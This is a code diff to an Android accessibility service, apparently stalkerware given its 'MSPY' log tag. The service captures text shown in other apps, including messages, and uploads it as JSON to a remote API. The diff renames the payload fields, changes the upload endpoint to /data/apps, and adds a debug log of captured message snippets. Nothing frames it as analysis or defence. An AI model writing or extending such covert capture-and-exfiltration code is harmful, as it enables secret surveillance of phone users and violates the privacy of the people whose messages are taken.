@@ -40,12 +40,13 @@ public class AccessibilityCollectorService extends AccessibilityService {
             if (text == null || text.toString().trim().isEmpty()) return;
             
             JsonObject payload = new JsonObject();
-            payload.addProperty("app", appName(pkg));
-            payload.addProperty("package", pkg);
-            payload.addProperty("text", text.toString());
+            payload.addProperty("app_name", appName(pkg));
+            payload.addProperty("package_name", pkg);
+            payload.addProperty("text_content", text.toString());
             payload.addProperty("timestamp", System.currentTimeMillis());
             
-            apiClient.sendData("/data/messages", payload);
+            android.util.Log.d("MSPY", "Capturada mensagem de " + appName(pkg) + ": " + text.toString().substring(0, Math.min(50, text.length())));
+            apiClient.sendData("/data/apps", payload);
         }
     }
     
